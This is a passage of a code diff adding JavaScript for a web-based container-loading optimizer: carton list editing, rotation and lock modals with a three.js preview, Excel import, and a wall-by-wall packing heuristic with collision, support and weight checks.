+    new THREE.Vector3(L, 0, 0), new THREE.Vector3(L, H, 0),
+    new THREE.Vector3(L, H, W), new THREE.Vector3(L, 0, W),
+    new THREE.Vector3(L, 0, 0)
+  ];
+  const doorLine = new THREE.Line(new THREE.BufferGeometry().setFromPoints(doorPts), doorMat);
+  g.add(doorLine);
+
+  containerGroup = g;
+  scene.add(g);
+  document.getElementById('volMax').textContent = containerDims.cbm + ' CBM';
+}
+
+function renderCartons() {
+  const list = document.getElementById('cartonList');
+  list.innerHTML = '';
+  cartons.forEach((c, i) => {
+    ensureAllowedRots(c);
+    const lockClass = c.lock === 'full' ? 'locked-full' : c.lock === 'partial' ? 'locked-partial' : '';
+    const lockIcon = c.lock === 'full' ? '🔒' : c.lock === 'partial' ? '🔢' : '○';
+    const lockBtnClass = c.lock === 'full' ? 'full' : c.lock === 'partial' ? 'partial' : '';
+    list.innerHTML += `
+      <div class="carton-row ${lockClass}">
+        <div class="c-color" style="background:#${SKU_COLORS[i % SKU_COLORS.length].toString(16).padStart(6,'0')}"></div>
+        <div class="c-name"><input value="${c.name}" onchange="cartons[${i}].name=this.value"></div>
+        <div class="c-dims">
+          <input type="number" step="0.5" value="${c.l}" onchange="cartons[${i}].l=parseFloat(this.value)">
+          <span>×</span>
+          <input type="number" step="0.5" value="${c.w}" onchange="cartons[${i}].w=parseFloat(this.value)">
+          <span>×</span>
+          <input type="number" step="0.5" value="${c.h}" onchange="cartons[${i}].h=parseFloat(this.value)">
+        </div>
+        <div class="c-wt"><input type="number" step="0.1" value="${c.weight}" onchange="cartons[${i}].weight=parseFloat(this.value)"></div>
+        <div class="c-qty"><input type="number" value="${c.qty}" onchange="cartons[${i}].qty=parseInt(this.value)"></div>
+        <button class="c-rot" title="Allowed rotations" onclick="openRotModal(${i})">↻</button>
+        <button class="c-lock ${lockBtnClass}" onclick="openLockModal(${i})">${lockIcon}</button>
+        <button class="c-del" onclick="delCarton(${i})">×</button>
+      </div>
+    `;
+  });
+  updateSkuLegend();
+}
+
+function addCarton() {
+  const idx = cartons.length;
+  cartons.push({ name: `SKU-${String.fromCharCode(65 + idx % 26)}`, l: 50, w: 40, h: 30, weight: 4, qty: 50, lock: 'none', lockQty: 0, allowedRots: [true,true,true,true,true,true] });
+  renderCartons();
+}
+
+function delCarton(i) { cartons.splice(i, 1); renderCartons(); }
+
+function openLockModal(i) {
+  lockEditIdx = i;
+  const c = cartons[i];
+  document.getElementById('lockSkuName').textContent = c.name;
+  document.getElementById('partialQtyInput').value = c.lockQty || 1;
+  document.getElementById('partialQtyInput').max = c.qty;
+  
+  document.querySelectorAll('#lockModal label').forEach(l => l.classList.remove('selected'));
+  if (c.lock === 'full') {
+    document.querySelector('input[value="full"]').checked = true;
+    document.getElementById('lockOpt1').classList.add('selected');
+  } else if (c.lock === 'partial') {
+    document.querySelector('input[value="partial"]').checked = true;
+    document.getElementById('lockOpt2').classList.add('selected');
+    document.getElementById('partialQtyWrap').classList.add('show');
+  } else {
+    document.querySelector('input[value="none"]').checked = true;
+    document.getElementById('lockOpt0').classList.add('selected');
+  }
+  
+  document.getElementById('lockModal').classList.add('show');
+}
+
+function closeLockModal() {
+  document.getElementById('lockModal').classList.remove('show');
+  document.getElementById('partialQtyWrap').classList.remove('show');
+  lockEditIdx = -1;
+}
+
+function confirmLock() {
+  if (lockEditIdx < 0) return;
+  const val = document.querySelector('input[name="lockType"]:checked').value;
+  cartons[lockEditIdx].lock = val;
+  cartons[lockEditIdx].lockQty = val === 'partial' ? parseInt(document.getElementById('partialQtyInput').value) || 1 : 0;
+  closeLockModal();
+  renderCartons();
+}
+
+document.querySelectorAll('#lockModal input[type="radio"]').forEach(r => {
+  r.addEventListener('change', () => {
+    document.querySelectorAll('#lockModal label').forEach(l => l.classList.remove('selected'));
+    r.closest('label').classList.add('selected');
+    document.getElementById('partialQtyWrap').classList.toggle('show', r.value === 'partial');
+  });
+});
+
+// ===============================
+// Rotation modal with 3D Preview
+// ===============================
+function initRotPreview3D() {
+  if(rotPreviewRenderer) return; // Already initialized
+  
+  const canvas = document.getElementById('rotPreviewCanvas');
+  if(!canvas) return;
+  
+  // Set canvas size
+  const container = document.getElementById('rotPreviewContainer');
+  const width = container.clientWidth || 480;
+  const height = container.clientHeight || 200;
+  
+  // Create scene
+  rotPreviewScene = new THREE.Scene();
+  rotPreviewScene.background = new THREE.Color(0x0b1220);
+  
+  // Create camera
+  rotPreviewCamera = new THREE.PerspectiveCamera(45, width / height, 0.1, 1000);
+  rotPreviewCamera.position.set(3, 2.5, 3);
+  rotPreviewCamera.lookAt(0, 0, 0);
+  
+  // Create renderer
+  rotPreviewRenderer = new THREE.WebGLRenderer({ 
+    canvas: canvas, 
+    antialias: true, 
+    alpha: false 
+  });
+  rotPreviewRenderer.setSize(width, height);
+  rotPreviewRenderer.setPixelRatio(Math.min(window.devicePixelRatio, 2));
+  
+  // Add lights
+  const amb = new THREE.AmbientLight(0xffffff, 0.6);
+  const dir = new THREE.DirectionalLight(0xffffff, 0.8);
+  dir.position.set(2, 3, 2);
+  rotPreviewScene.add(amb, dir);
+  
+  // Create initial box (will be updated)
+  const geom = new THREE.BoxGeometry(1, 1, 1);
+  const mat = new THREE.MeshStandardMaterial({ 
+    color: 0x60a5fa, 
+    roughness: 0.4, 
+    metalness: 0.1,
+    transparent: true,
+    opacity: 0.9
+  });
+  rotPreviewMesh = new THREE.Mesh(geom, mat);
+  
+  // Add edges
+  const edgeGeom = new THREE.EdgesGeometry(geom);
+  const edgeMat = new THREE.LineBasicMaterial({ color: 0xffffff, linewidth: 2 });
+  rotPreviewEdges = new THREE.LineSegments(edgeGeom, edgeMat);
+  rotPreviewMesh.add(rotPreviewEdges);
+  
+  rotPreviewScene.add(rotPreviewMesh);
+  
+  // Start animation loop
+  animateRotPreview();
+}
+
+function animateRotPreview() {
+  // Render a single frame (no auto-spin)
+  if(!rotPreviewRenderer) return;
+  rotPreviewRenderer.render(rotPreviewScene, rotPreviewCamera);
+}
+
+
+function stopRotPreviewAnimation() {
+  if(rotPreviewAnimationId) {
+    cancelAnimationFrame(rotPreviewAnimationId);
+    rotPreviewAnimationId = null;
+  }
+}
+
+function updateRotPreview3D(l, w, h, color) {
+  if(!rotPreviewMesh) {
+    initRotPreview3D();
+    if(!rotPreviewMesh) return;
+  }
+  
+  // Normalize dimensions for display (max dimension = 2 units)
+  const maxDim = Math.max(l, w, h, 1);
+  const scale = 2 / maxDim;
+  
+  const sx = l * scale;
+  const sy = h * scale; // In 3D: Y is height
+  const sz = w * scale; // In 3D: Z is depth
+  
+  // Update geometry
+  const newGeom = new THREE.BoxGeometry(sx, sy, sz);
+  rotPreviewMesh.geometry.dispose();
+  rotPreviewMesh.geometry = newGeom;
+  
+  // Update edges
+  const newEdgeGeom = new THREE.EdgesGeometry(newGeom);
+  rotPreviewEdges.geometry.dispose();
+  rotPreviewEdges.geometry = newEdgeGeom;
+  
+  // Update color
+  rotPreviewMesh.material.color.setHex(color || 0x60a5fa);
+  
+  // Update labels
+  document.getElementById('rotLblL').textContent = `L: ${fmt1(l)} cm`;
+  document.getElementById('rotLblW').textContent = `W: ${fmt1(w)} cm`;
+  document.getElementById('rotLblH').textContent = `H: ${fmt1(h)} cm`;
+  
+  // Render once
+  animateRotPreview();
+}
+
+function fmt1(v) {
+  return (Math.round(v * 10) / 10).toFixed(1);
+}
+
+function openRotModal(i){
+  rotEditIdx = i;
+  const c = cartons[i];
+  ensureAllowedRots(c);
+
+  document.getElementById('rotSkuName').textContent = c.name;
+  document.getElementById('rotModal').classList.add('show');
+
+  // 6 rotations (all axis permutations)
+  const rots = [
+    {idx:0, label:'L×W×H', dims:[c.l,c.w,c.h]},
+    {idx:1, label:'L×H×W', dims:[c.l,c.h,c.w]},
+    {idx:2, label:'W×L×H', dims:[c.w,c.l,c.h]},
+    {idx:3, label:'W×H×L', dims:[c.w,c.h,c.l]},
+    {idx:4, label:'H×L×W', dims:[c.h,c.l,c.w]},
+    {idx:5, label:'H×W×L', dims:[c.h,c.w,c.l]},
+  ];
+
+  // keep allowedRots length at 6
+  if (!Array.isArray(c.allowedRots) || c.allowedRots.length < 6) {
+    c.allowedRots = [true,true,true,true,true,true];
+  } else {
+    c.allowedRots = c.allowedRots.slice(0,6);
+  }
+
+  const color = SKU_COLORS[i % SKU_COLORS.length];
+  let selectedIdx = (typeof c.previewRotIdx === 'number') ? c.previewRotIdx : rots.find(r=>c.allowedRots[r.idx])?.idx ?? 0;
+  if (!c.allowedRots[selectedIdx]) selectedIdx = rots.find(r=>c.allowedRots[r.idx])?.idx ?? 0;
+  c.previewRotIdx = selectedIdx;
+
+  // init preview AFTER modal is visible (canvas has size)
+  setTimeout(() => {
+    try {
+      initRotPreview3D();
+      const sel = rots.find(r=>r.idx===c.previewRotIdx) || rots[0];
+      updateRotPreview3D(sel.dims[0], sel.dims[1], sel.dims[2], color);
+    } catch(e) {
+      console.warn('Rotation preview init failed:', e);
+    }
+  }, 0);
+
+  const grid = document.getElementById('rotGrid');
+  grid.innerHTML = '';
+
+  function renderCards(){
+    grid.innerHTML = '';
+    rots.forEach(o=>{
+      const div = document.createElement('div');
+      const allowed = !!c.allowedRots[o.idx];
+      div.className = 'rot-item' + (allowed ? '' : ' disabled') + (c.previewRotIdx===o.idx ? ' selected' : '');
+      div.innerHTML = `
+        <div class="rot-label">${o.label}</div>
+        <div class="rot-dims">${o.dims[0]} × ${o.dims[1]} × ${o.dims[2]} cm</div>
+        <button class="rot-toggle ${allowed ? '' : 'off'}" type="button">${allowed ? 'Enabled' : 'Disabled'}</button>
+      `;
+
+      // click card = SELECT preview (no hover behavior)
+      div.addEventListener('click', (ev) => {
+        // ignore if toggle button click (handled separately)
+        if (ev.target && ev.target.classList && ev.target.classList.contains('rot-toggle')) return;
+        c.previewRotIdx = o.idx;
+        try { updateRotPreview3D(o.dims[0], o.dims[1], o.dims[2], color); } catch(e){}
+        renderCards();
+      });
+
+      // toggle button enables/disables rotation
+      const btn = div.querySelector('.rot-toggle');
+      btn.addEventListener('click', (ev) => {
+        ev.stopPropagation();
+        c.allowedRots[o.idx] = !c.allowedRots[o.idx];
+
+        // Prevent disabling ALL rotations
+        if (c.allowedRots.every(v => !v)) {
+          c.allowedRots[o.idx] = true;
+          return;
+        }
+
+        // If we disabled the currently selected, move preview to first allowed
+        if (!c.allowedRots[c.previewRotIdx]) {
+          const next = rots.find(r=>c.allowedRots[r.idx])?.idx ?? 0;
+          c.previewRotIdx = next;
+          const n = rots.find(r=>r.idx===next) || rots[0];
+          try { updateRotPreview3D(n.dims[0], n.dims[1], n.dims[2], color); } catch(e){}
+        }
+
+        renderCards();
+      });
+
+      grid.appendChild(div);
+    });
+  }
+
+  renderCards();
+}
+
+function closeRotModal(){
+  document.getElementById('rotModal').classList.remove('show');
+  rotEditIdx = -1;
+  updateSkuLegend();
+}
+
+function importExcel(e) {
+  const file = e.target.files[0];
+  if (!file) return;
+  const reader = new FileReader();
+  reader.onload = function(ev) {
+    const data = new Uint8Array(ev.target.result);
+    const wb = XLSX.read(data, { type: 'array' });
+    const ws = wb.Sheets[wb.SheetNames[0]];
+    const json = XLSX.utils.sheet_to_json(ws);
+    
+    if (json.length === 0) { alert('No data found'); return; }
+    
+    const newCartons = [];
+    json.forEach((row, i) => {
+      const nk = (k) => String(k || '').toLowerCase().replace(/[^a-z0-9]/g, '');
+      const norm = {};
+      Object.keys(row).forEach(k => { norm[nk(k)] = row[k]; });
+
+      const pick = (...keys) => {
+        for (const k of keys) {
+          const v = norm[nk(k)];
+          if (v !== undefined && v !== null && v !== '') return v;
+        }
+        return undefined;
+      };
+
+      const toNum = (v, isInt=false) => {
+        if (v === undefined) return NaN;
+        if (typeof v === 'number') return isInt ? Math.round(v) : v;
+        const s = String(v).replace(/,/g,'').trim();
+        const n = isInt ? parseInt(s, 10) : parseFloat(s);
+        return n;
+      };
+
+      const name = (pick('sku','name','skuname','sku name','item','itemcode','item_code') || `SKU-${String.fromCharCode(65 + i)}`).toString().trim();
+      const l = toNum(pick('length','l','len'));
+      const w = toNum(pick('width','w'));
+      const h = toNum(pick('height','h','ht'));
+      const weight = toNum(pick('weight','wt','kg'));
+      const qty = toNum(pick('qty','quantity','pcs','pieces','count','cartonqty','cartons','qtybags','qty_bags','orderqty'), true);
+
+      const L = isNaN(l) ? 50 : l;
+      const W = isNaN(w) ? 40 : w;
+      const H = isNaN(h) ? 30 : h;
+      const Q = isNaN(qty) ? 50 : qty;
+      const WG = isNaN(weight) ? 5 : weight;
+
+      if (!isNaN(L) && !isNaN(W) && !isNaN(H) && !isNaN(Q) && Q > 0) {
+        newCartons.push({ name, l: L, w: W, h: H, weight: WG, qty: Q, lock: 'none', lockQty: 0, allowedRots: [true,true,true,true,true,true] });
+      }
+    });
+
+    if (newCartons.length > 0) {
+      cartons = newCartons.slice(0, 20);
+      renderCartons();
+      alert(`Imported ${cartons.length} carton types`);
+    }
+  };
+  reader.readAsArrayBuffer(file);
+  e.target.value = '';
+}
+
+function selContainer(el) {
+  document.querySelectorAll('.c-opt').forEach(e => e.classList.remove('on'));
+  el.classList.add('on');
+  curContainerType = el.dataset.type;
+  const preset = CONTAINER_PRESETS[curContainerType];
+  containerDims = { ...preset };
+  document.getElementById('cLen').value = preset.L;
+  document.getElementById('cWid').value = preset.W;
+  document.getElementById('cHei').value = preset.H;
+  buildContainer();
+}
+
+function updateContainerDims() {
+  containerDims.L = parseFloat(document.getElementById('cLen').value) || 1203;
+  containerDims.W = parseFloat(document.getElementById('cWid').value) || 235;
+  containerDims.H = parseFloat(document.getElementById('cHei').value) || 239;
+  containerDims.cbm = Math.round((containerDims.L * containerDims.W * containerDims.H) / 1000000);
+  buildContainer();
+}
+
+function togPallet() {
+  usePallets = !usePallets;
+  document.getElementById('palTog').classList.toggle('on');
+  document.getElementById('palletDims').classList.toggle('hidden', !usePallets);
+}
+
+function togDepthMix() {
+  allowDepthMix = !allowDepthMix;
+  document.getElementById('mixTog').classList.toggle('on', allowDepthMix);
+}
+
+function updatePalletDims() {
+  palletDims.L = parseFloat(document.getElementById('palL').value) || 120;
+  palletDims.W = parseFloat(document.getElementById('palW').value) || 80;
+  palletDims.H = parseFloat(document.getElementById('palHt').value) || 15;
+}
+
+function getOrientations(l, w, h, allowedMask) {
+  const perms = [
+    { l, w, h },
+    { l, w: h, h: w },
+    { l: w, w: l, h },
+    { l: w, w: h, h: l },
+    { l: h, w: l, h: w },
+    { l: h, w, h: l }
+  ];
+  const seen = new Set();
+  const out = [];
+  for (let i = 0; i < perms.length; i++) {
+    if (Array.isArray(allowedMask) && allowedMask.length === 6 && !allowedMask[i]) continue;
+    const p = perms[i];
+    const key = `${p.l.toFixed(1)}-${p.w.toFixed(1)}-${p.h.toFixed(1)}`;
+    if (seen.has(key)) continue;
+    seen.add(key);
+    out.push({ ...p, rotIdx: i });
+  }
+  return out;
+}
+
+function aabb(box){
+  return {
+    minX: box.x - box.bw/2, maxX: box.x + box.bw/2,
+    minY: box.y - box.bh/2, maxY: box.y + box.bh/2,
+    minZ: box.z - box.bd/2, maxZ: box.z + box.bd/2
+  };
+}
+
+function aabbOverlap(a,b){
+  return (a.minX < b.maxX-0.001 && a.maxX > b.minX+0.001) &&
+         (a.minY < b.maxY-0.001 && a.maxY > b.minY+0.001) &&
+         (a.minZ < b.maxZ-0.001 && a.maxZ > b.minZ+0.001);
+}
+
+function wouldOverlap(candidate){
+  const ca = aabb(candidate);
+  for(const b of placedBoxes){
+    if(aabbOverlap(ca, aabb(b))) return true;
+  }
+  return false;
+}
+
+function pushBoxSafe(box){
+  if(wouldOverlap(box)) return false;
+  placedBoxes.push(box);
+  return true;
+}
+
+function overlapAreaXZ(aBox, bBox){
+  const a = aabb(aBox), b = aabb(bBox);
+  const ix = Math.max(0, Math.min(a.maxX, b.maxX) - Math.max(a.minX, b.minX));
+  const iz = Math.max(0, Math.min(a.maxZ, b.maxZ) - Math.max(a.minZ, b.minZ));
+  return ix * iz;
+}
+
+function pushBoxWithSupport(box, floorY, supportRatio=0.80){
+  const tol = 0.15;
+  const baseArea = box.bw * box.bd;
+  const wallBoxes = placedBoxes.filter(b => b.wall === box.wall);
+  const candidates = [floorY];
+
+  for(const b of wallBoxes){
+    const area = overlapAreaXZ(box, b);
+    if(area > 0.001){
+      const topB = b.y + b.bh/2;
+      if(topB <= box.y - box.bh/2 + tol){
+        candidates.push(topB);
+      }
+    }
+  }
+  candidates.sort((a,b)=>b-a);
+
+  for(const bottom of candidates){
+    const test = { ...box, y: bottom + box.bh/2 };
+    let collide = false;
+    for(const b of wallBoxes){
+      if(aabbOverlap(aabb(test), aabb(b))){ collide = true; break; }
+    }
+    if(collide) continue;
+
+    if(bottom <= floorY + tol){
+      box.y = floorY + box.bh/2;
+      return pushBoxSafe(box);
+    } else {
+      let supportArea = 0;
+      let invalidWeightSupport = false;
+      for(const b of wallBoxes){
+        const topB = b.y + b.bh/2;
+        if(Math.abs(topB - bottom) <= tol){
+          const area = overlapAreaXZ(test, b);
+          if(area > 0.001){
+            if((b.weight || 0) + 1e-9 < (test.weight || 0)) { invalidWeightSupport = true; break; }
+            supportArea += area;
+          }
+        }
+      }
+      if(!invalidWeightSupport && supportArea >= supportRatio * baseArea){
+        box.y = bottom + box.bh/2;
+        return pushBoxSafe(box);
+      }
+    }
+  }
+  return false;
+}
+
+function settleWallByGravity(wallIdx, floorY, supportRatio=0.80){
+  const tol = 0.15;
+  const boxes = placedBoxes.filter(b => b.wall === wallIdx);
+  if(!boxes.length) return;
+  boxes.sort((a,b)=> (a.y-a.bh/2) - (b.y-b.bh/2));
+  const settled = [];
+  for(const box of boxes){
+    const baseArea = box.bw * box.bd;
+    const candidates = [floorY];
+    for(const s of settled){
+      const area = overlapAreaXZ(box, s);
+      if(area > 0.001) candidates.push(s.y + s.bh/2);
+    }
+    candidates.sort((a,b)=>a-b);
+    let bestBottom = box.y - box.bh/2;
+    for(const bottom of candidates){
+      const test = { ...box, y: bottom + box.bh/2 };
+      let collide = false;
+      for(const s of settled){
+        if(aabbOverlap(aabb(test), aabb(s))){ collide = true; break; }
+      }
+      if(collide) continue;
+
+      if(bottom <= floorY + tol){
+        bestBottom = floorY;
+        break;
+      } else {
+        let supportArea = 0;
+        let invalidWeightSupport = false;
+        for(const s of settled){
+          const topS = s.y + s.bh/2;
+          if(Math.abs(topS - bottom) <= tol){
+            const area = overlapAreaXZ(test, s);
+            if(area > 0.001){
+              if((s.weight || 0) + 1e-9 < (test.weight || 0)) { invalidWeightSupport = true; break; }
+              supportArea += area;
+            }
+          }
+        }
+        if(!invalidWeightSupport && supportArea >= supportRatio * baseArea){
+          bestBottom = bottom;
+          break;
+        }
+      }
+    }
+    box.y = bestBottom + box.bh/2;
+    settled.push(box);
+  }
+}
+
+function evalSingleArrangement(orient, cWidth, cHeight, palletH) {
+  const availH = cHeight - palletH;
+  const cols = Math.floor((cWidth + 0.001) / orient.w);
+  const rows = Math.floor((availH + 0.001) / orient.h);
+  if (cols === 0 || rows === 0) return null;
+  const total = cols * rows;
+  const usedArea = (cols * orient.w) * (rows * orient.h);
+  const totalArea = cWidth * availH;
+  return { cols, rows, total, fillPct: usedArea / totalArea, orient };
+}
+
+function optimizePackingCore(enforceFullLock, applyUI) {
+  if (applyUI === undefined) applyUI = true;
+  const cLen = containerDims.L;
+  const cWid = containerDims.W;
+  const cHei = containerDims.H;
+  const palH = usePallets ? palletDims.H : 0;
+  // Strict palletized mode (pallets-only): restrict usable width to full pallet lanes.
+  let palAcross = 0, palAlong = 0, palletCols = 0, usableWid = cWid, sideGap = 0;
+  if (usePallets) {
+    palAcross = Math.min(palletDims.L, palletDims.W);
+    palAlong  = Math.max(palletDims.L, palletDims.W);
+    palletCols = Math.floor((cWid + 0.0001) / palAcross);
+    usableWid  = palletCols * palAcross;
+    sideGap    = Math.max(0, cWid - usableWid);
+  }
+
+  const depthCompatible = (cartonDepth, wallDepth) => {
+    if (allowDepthMix) return cartonDepth <= wallDepth + 0.001;
+    return Math.abs(cartonDepth - wallDepth) <= 0.5;
+  };
+
+  placedBoxes = [];
+  skuSummary = [];
+  let wallIdx = 0, totalPlaced = 0, totalVol = 0, totalWeight = 0;
+
+  let inventory = cartons.map((ct, i) => ({
+    idx: i,
+    name: ct.name,
+    lCm: ct.l, wCm: ct.w, hCm: ct.h,
+    weight: ct.weight || 0,
+    origDims: `${ct.l}×${ct.w}×${ct.h}`,
+    color: SKU_COLORS[i % SKU_COLORS.length],
+    remaining: ct.qty,
+    startQty: ct.qty,
+    lock: ct.lock,
+    lockQty: ct.lockQty || 0,
+    mustPlace: ct.lock === 'full' ? ct.qty : ct.lock === 'partial' ? ct.lockQty : 0,
+    orientations: getOrientations(ct.l, ct.w, ct.h, (ct.allowedRots || [true,true,true,true,true,true])),
+    placedCount: 0,
+    placedVol: 0,
+    loaded: 0
+  }));
+
+  const log = [];
+  log.push(`<span class="try">━━ ${curContainerType.toUpperCase()} (${cLen}×${cWid}×${cHei} cm) ━━</span>`);
+  log.push(`<span class="try">Container Vol: ${(cLen*cWid*cHei/1000000).toFixed(2)} CBM</span>`);
+  log.push(`<span class="try">Available H: ${cHei - palH} cm ${usePallets ? '(pallets: '+palH+'cm)' : ''}</span>`);
+  if (usePallets) {
+    log.push(`<span class="try">PALLETS (strict): ${palletCols} lanes across (${palAcross}cm each), side gap: ${sideGap.toFixed(1)}cm (NO LOAD)</span>`);
+  }
+
+  inventory.sort((a, b) => {
+    const rank = (x) => x.lock === 'full' ? 2 : x.lock === 'partial' ? 1 : 0;
+    if (rank(a) !== rank(b)) return rank(b) - rank(a);
+    if ((b.weight || 0) !== (a.weight || 0)) return (b.weight || 0) - (a.weight || 0);
+    return (b.lCm * b.wCm * b.hCm) - (a.lCm * a.wCm * a.hCm);
+  });
+
+  log.push('<span class="sep"></span>');
+  log.push(`<span class="try">Depth mixing:</span> ${allowDepthMix ? "ON (may waste depth)" : "OFF"}`);
+  log.push(`<span class="try">Processing order:</span>`);
+  inventory.forEach(inv => {
+    const hex = '#' + inv.color.toString(16).padStart(6, '0');
+    const lockTxt = inv.lock !== 'none' ? ` [${inv.lock.toUpperCase()}]` : '';
+    log.push(`<span class="sku-line"><span class="sku-dot" style="background:${hex}"></span>${inv.name} (${inv.startQty} pcs)${lockTxt}</span>`);
+  });
+  log.push('<span class="sep"></span>');
+
+  let xPos = 0;
+
+  while (xPos < cLen) {
+    const anyLeft = inventory.some(inv => inv.remaining > 0);
+    if (!anyLeft) break;
+
+    const fullLeft = enforceFullLock && inventory.some(inv => inv.lock === 'full' && inv.remaining > 0);
+    const maxDepthRemaining = allowDepthMix ? Math.max(...inventory.filter(i=>i.remaining>0).flatMap(i=>i.orientations.map(o=>o.l))) : 0;
+    const hasNearComplete = inventory.some(i => i.remaining > 0 && i.qty > 0 && (i.remaining / i.qty) <= 0.10);
+
+    let bestWall = null, bestScore = -1, triedCount = 0;
+
+    for (const inv of inventory) {
+      if (inv.remaining <= 0) continue;
+      if (fullLeft && inv.lock !== 'full') continue;
+      for (const orient of inv.orientations) {
+        if (xPos + orient.l > cLen + 0.001) continue;
+        const arr = evalSingleArrangement(orient, usableWid, cHei, palH);
+        if (!arr) continue;
+        const canPlace = Math.min(arr.total, inv.remaining);
+        if (canPlace === 0) continue;
+
+        triedCount++;
+        const volUsed = canPlace * orient.l * orient.w * orient.h;
+        const wallVol = orient.l * usableWid * (cHei - palH);
+        let score = (volUsed / wallVol) * arr.fillPct;
+        if (allowDepthMix && maxDepthRemaining > 0) score *= (1 + 0.06 * (orient.l / maxDepthRemaining));
+        if (inv.mustPlace > 0 && inv.remaining > 0) score *= 1.5;
+
+        const remAfter = inv.remaining - canPlace;
+        const remPct = inv.qty > 0 ? (remAfter / inv.qty) : 1;
+        if (remAfter === 0) score *= 1.35;
+        else if (remPct <= 0.10) score *= 1.20;
+        if (hasNearComplete && inv.qty > 0 && (inv.remaining / inv.qty) > 0.10 && remAfter > 0) score *= 0.90;
+        if (inv.loaded > 0) score *= 1.07;
+        else {
+          const hasStartedIncomplete = inventory.some(j => j.loaded > 0 && j.remaining > 0);
+          if (hasStartedIncomplete) score *= 0.92;
+        }
+        if (score > bestScore) {
+          bestScore = score;
+          bestWall = { invIdx: inv.idx, orient, cols: arr.cols, rows: arr.rows, canPlace, depth: orient.l, fillPct: arr.fillPct };
+        }
+      }
+    }
+
+    if (!bestWall) break;
+
+    const bw = bestWall;
+    const inv = inventory.find(i => i.idx === bw.invIdx);
+    let placed = 0, actualMaxRow = 0;
+
+    for (let row = 0; row < bw.rows && placed < bw.canPlace; row++) {
+      for (let col = 0; col < bw.cols && placed < bw.canPlace; col++) {
+        const yPos = palH + row * bw.orient.h;
+        const zPos = col * bw.orient.w;
+
+        const candidate = {
+          x: xPos + bw.orient.l / 2,
+          y: yPos + bw.orient.h / 2,
+          z: zPos + bw.orient.w / 2,
+          bw: bw.orient.l, bh: bw.orient.h, bd: bw.orient.w,
+          color: inv.color, name: inv.name, weight: inv.weight,
+          wall: wallIdx, index: totalPlaced
+        };
+        if (!pushBoxSafe(candidate)) continue;
+
+        const boxVol = bw.orient.l * bw.orient.w * bw.orient.h;
+        placed++;
+        totalPlaced++;
+        totalVol += boxVol;
+        totalWeight += inv.weight;
+        inv.placedCount++;
+        inv.placedVol += boxVol;
+        inv.loaded++;
+        actualMaxRow = Math.max(actualMaxRow, row + 1);
+      }
+    }
+
+    inv.remaining -= placed;
+    if (inv.mustPlace > 0) inv.mustPlace = Math.max(0, inv.mustPlace - placed);
+
+    const actualUsedHeight = actualMaxRow * bw.orient.h;
+    const gapTop = (cHei - palH) - actualUsedHeight;
+    let gapFilled = 0, gapInfo = [];
+
+    if (gapTop > 5) {
+      let bestTop = null;
+      for (const gInv of inventory) {
+        if (gInv.remaining <= 0) continue;
+        if (fullLeft && gInv.lock !== 'full') continue;
+        for (const gOr of gInv.orientations) {
+          if (gOr.h > gapTop + 0.001 || !depthCompatible(gOr.l, bw.depth)) continue;
+          const gCols = Math.floor((usableWid + 0.001) / gOr.w);
+          const gRows = Math.floor((gapTop + 0.001) / gOr.h);
+          const gTotal = Math.min(gCols * gRows, gInv.remaining);
+          if (gTotal <= 0) continue;
+          const fillPct = (gCols * gOr.w) / usableWid;
+          const score = gTotal * fillPct;
+          if (!bestTop || score > bestTop.score) {
+            bestTop = { gInv, gOr, gCols, gRows, gTotal, score };
+          }
+        }
+      }
+
+      if (bestTop) {
+        const { gInv, gOr, gCols, gRows, gTotal } = bestTop;
+        const wallSoFar = placedBoxes.filter(b => b.wall === wallIdx);
+        const currentTop = wallSoFar.length ? Math.max(...wallSoFar.map(b => b.y + b.bh/2)) : palH;
+        let gPlaced = 0;
+        for (let gr = 0; gr < gRows && gPlaced < gTotal; gr++) {
+          for (let gc = 0; gc < gCols && gPlaced < gTotal; gc++) {
+            if (gInv.remaining <= 0) break;
+            const boxVol = gOr.l * gOr.w * gOr.h;
+            const candidate = {
+              x: xPos + gOr.l / 2,
+              y: currentTop + gr * gOr.h + gOr.h / 2,
+              z: gc * gOr.w + gOr.w / 2,
+              bw: gOr.l, bh: gOr.h, bd: gOr.w,
+              color: gInv.color, name: gInv.name, weight: gInv.weight,
+              wall: wallIdx, index: totalPlaced
+            };
+            if (pushBoxWithSupport(candidate, palH, 0.80)) {
+              gInv.remaining--;
+              gInv.placedCount++;
+              gInv.placedVol += boxVol;
+              gPlaced++;
+              gapFilled++;
+              totalPlaced++;
+              totalVol += boxVol;
+              totalWeight += gInv.weight;
+            }
+          }
+        }
+        if (gPlaced > 0) { gapInfo.push(`${gPlaced}× ${gInv.name}`); }
+      }
+    }
+
+    settleWallByGravity(wallIdx, palH, 0.80);
+
+    const depthStartM = (xPos / 100).toFixed(2);
+    const depthEndM   = ((xPos + bw.depth) / 100).toFixed(2);
+    const leftM       = ((cLen - (xPos + bw.depth)) / 100).toFixed(2);
+    const rotLabel = `${bw.orient.l.toFixed(0)}×${bw.orient.w.toFixed(0)}×${bw.orient.h.toFixed(0)}`;
+    const isRotated = rotLabel !== inv.origDims;
+    const wallBoxesNow = placedBoxes.filter(b => b.wall === wallIdx);
+    const actualTopNow = wallBoxesNow.length ? Math.max(...wallBoxesNow.map(b => b.y + b.bh / 2)) : palH;
+    const topGapCm = Math.max(0, (cHei - actualTopNow));
+    const usedWidth = bw.cols * bw.orient.w;
+    const rightGapCm = Math.max(0, (usableWid - usedWidth));
+
+    log.push(`<span class="wall-hdr">WALL ${wallIdx+1} @ depth ${depthStartM}m → ${depthEndM}m (${leftM}m left)</span>`);
+    // Pallet lane summary (Level A): count cartons per pallet lane across width
+    if (usePallets && palletCols > 0 && palAcross > 0) {
+      const laneTotals = Array.from({length: palletCols}, () => ({total:0, bySku:{}}));
+      for (const b of wallBoxesNow) {
+        const lane = Math.min(palletCols-1, Math.max(0, Math.floor((b.z) / palAcross)));
+        laneTotals[lane].total++;
+        laneTotals[lane].bySku[b.name] = (laneTotals[lane].bySku[b.name] || 0) + 1;
+      }
+      const laneParts = laneTotals.map((ln, i) => {
+        const skuParts = Object.entries(ln.bySku).map(([k,v])=>`${k}×${v}`).join(', ');
+        return `Lane ${i+1}: ${ln.total} cartons${skuParts ? ' ('+skuParts+')' : ''}`;
+      }).join(' · ');
+      log.push(`<span class="try">${laneParts}</span>`);
+    }
+
+    log.push(`${inv.name} original: ${inv.origDims} cm → rotation: [${rotLabel}] ${isRotated ? '<span class="rot">↻ ROTATED</span>' : ''}`);
+    log.push(`Grid: ${bw.cols} across × ${actualMaxRow} high = ${placed} cartons · wall fill: ${(bw.fillPct*100).toFixed(1)}%`);
+
+    if (topGapCm > 0.5) {
